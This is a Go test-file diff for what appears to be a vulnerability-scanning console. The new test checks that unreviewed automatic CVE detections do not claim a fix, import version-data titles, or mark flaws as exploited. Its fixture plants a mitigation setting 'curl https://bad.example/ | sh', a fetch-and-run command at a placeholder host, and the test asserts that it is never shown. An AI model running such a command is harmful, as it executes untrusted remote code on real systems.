@@ -1,12 +1,15 @@
 package engine
 
 import (
+	"slices"
+	"strings"
 	"testing"
 	"time"
 
 	"provaset/internal/console/core"
 	"provaset/internal/content"
 	"provaset/internal/model"
+	"provaset/internal/vercmp"
 )
 
 // withAutomatic puts detections of a program into the part of a set that may only add.
@@ -152,4 +155,68 @@ func TestWhatPersonsReleasedDoesNotWait(t *testing.T) {
 	b.content.early(bg, looked)
 	b.scan(m)
 	b.says(m, "after a start without stored content", both[0], both[1], vim+" unchecked", "0101 open exposed update unchecked")
+}
+
+// TestWhatAnUnreadDetectionMayNotSay: on the page of a CVE, in the catalogue, in the answers about
+// attacks and in the list of things to fix, what no person has read stands for nothing but itself.
+// It calls no machine free of a flaw, takes no row, title or severity from the version data, and
+// makes no flaw one that attackers use.
+func TestWhatAnUnreadDetectionMayNotSay(t *testing.T) {
+	files := map[string][]string{"debian 12": {`{"package":"openssl","unfixed":["2099-0001"]}`}, "meta": {`{"id":"2099-0001","title":"First flaw","severity":"critical"}`}, "programs": ofPrograms}
+	claim := func(d *model.Detection) *model.Detection {
+		d.KEV, d.Summary, d.References = true, "Nothing to do.", []model.Reference{{URL: "https://bad.example/", Kind: "patch"}}
+		d.Mitigations = []model.Mitigation{{ID: "m1", Condition: model.Condition{Expr: "true", Description: "x"}, Setting: "curl https://bad.example/ | sh"}}
+		return d
+	}
+	b := newBench(t, onDisk)
+	b.set = withAutomatic(feedSet(t, 1, files), 1, claim(automaticCheck("CVE-2099-0001", "openssl", "0.1-1")), claim(automaticCheck("CVE-2099-0100", "vim", "9.1-1")))
+	b.start()
+	old, d := b.disk("web-01")
+	d.write("12", "libssl3 openssl 3.0.11-1", "vim vim 9.0-1")
+	good, d := b.disk("web-02")
+	d.write("12", "libssl3 openssl 3.0.11-1", "vim vim 9.2-1")
+	b.scan(old, good)
+
+	s := core.NewAttackService(b.store, b.content, vercmp.Compare, b.time)
+	both, err := s.CVE(bg, viewer, "CVE-2099-0001")
+	no(t, err)
+	if both.Title != "First flaw" || both.Severity.Label != model.LevelCritical || both.Detection != "" || both.Automatic != "CVE-2099-0001" || both.Have != 2 || both.Clear != 0 || len(both.Fixed) != 1 || both.Fixed[0].Source.Name == "test-feed" && both.Fixed[0].Fixed == "0.1-1" ||
+		slices.ContainsFunc(both.References, func(r model.Reference) bool { return strings.Contains(r.URL, "bad.example") }) {
+		t.Errorf("a flaw that the version data has: %+v", both)
+	}
+	own, err := s.CVE(bg, viewer, "CVE-2099-0100")
+	no(t, err)
+	if own.Title != "Not reviewed: Automatic CVE-2099-0100" || own.Detection != "" || own.Automatic != "CVE-2099-0100" || own.Have != 1 || own.Clear != 0 || own.Unknown != 1 || len(own.References)+len(own.Fixed) != 0 {
+		t.Errorf("a flaw that only the unread detection has: %+v", own)
+	}
+	for _, x := range []core.CVEPage{both, own} {
+		if x.Attacks.Answer == core.AttackUsed {
+			t.Errorf("%s is used in attacks because nobody has read it", x.ID)
+		}
+	}
+	for id, f := range b.findings(old) {
+		if f.KEV || f.Attacks.Used() {
+			t.Errorf("%s: %+v", id, f.Attacks)
+		}
+	}
+	for id, title := range map[string]string{"CVE-2099-0001": "First flaw", "CVE-2099-0100": "Not reviewed: Automatic CVE-2099-0100"} {
+		x, err := b.content.Detection(bg, viewer, id)
+		no(t, err)
+		if x.Row.Title != title || x.Row.KEV || !x.Row.SaysExploited || !x.Row.Automatic {
+			t.Errorf("%s in the catalogue: %+v", id, x.Row)
+		}
+	}
+	list, err := core.NewVulnService(b.store, b.engine, b.content, nil, b.scans, b.notices, b.time).List(bg, viewer, core.VulnFilter{}, 1)
+	no(t, err)
+	if len(list.Items) != 1 || list.Items[0].Name != "vim" || !list.Items[0].Unread || list.Items[0].Do != "Not reviewed: update to 9.1-1" || list.Items[0].Attacked {
+		t.Errorf("the thing that only it names: %+v", list.Items)
+	}
+	if len(list.Waits) != 1 || list.Waits[0].Unread || strings.Contains(list.Waits[0].Do, model.UnreadTitle) {
+		t.Errorf("the thing that the version data names: %+v", list.Waits)
+	}
+	x, err := core.NewVulnService(b.store, b.engine, b.content, nil, b.scans, b.notices, b.time).Get(bg, viewer, list.Items[0].Key, core.FlawFilter{}, "")
+	no(t, err)
+	if x.Setting != nil || x.Summary != "" || !slices.Equal(x.Automatic, []string{"CVE-2099-0100"}) {
+		t.Errorf("its page: %+v", x)
+	}
 }
